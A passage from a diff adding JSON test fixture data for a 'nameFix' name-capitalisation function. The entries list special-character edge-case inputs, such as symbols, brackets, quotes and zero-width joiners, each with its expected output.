+                "result": "Name±test"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 5,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "x²+y²"
+                ],
+                "result": "X²+y²"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 6,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "∑smith"
+                ],
+                "result": "∑smith"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 7,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "∞name"
+                ],
+                "result": "∞name"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 8,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "!!!!!name!!!!!"
+                ],
+                "result": "!!!!!name!!!!!"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 9,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "?????test?????"
+                ],
+                "result": " Test "
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 10,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    ".....dot....."
+                ],
+                "result": " Dot "
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 11,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "(name)"
+                ],
+                "result": "(name)"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 12,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "[test]"
+                ],
+                "result": "[test]"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 13,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "{value}"
+                ],
+                "result": "{value}"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 14,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "<angle>"
+                ],
+                "result": "<angle>"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 15,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "\"quoted\""
+                ],
+                "result": "\"quoted\""
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 16,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "'single'"
+                ],
+                "result": "'single'"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 17,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "`backtick`"
+                ],
+                "result": "`backtick`"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 18,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "name@domain"
+                ],
+                "result": "Name@domain"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 19,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "test#hash"
+                ],
+                "result": "Test#hash"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 20,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "user%percent"
+                ],
+                "result": "User%percent"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 21,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "key=value"
+                ],
+                "result": "Key=value"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 22,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "name\\u200Ctest"
+                ],
+                "result": "Name\\u200ctest"
+            }
+        ]
+    },
+    {
+        "testClass": "NameFixNegativeFlowTest",
+        "test": "specialCharacterEdgeCases",
+        "dataSet": 23,
+        "calls": [
+            {
+                "method": "nameFix",
+                "arguments": [
+                    "name\\u200Dtest"
+                ],
+                "result": "Name\\u200dtest"
+            }
+        ]
+    }
+]
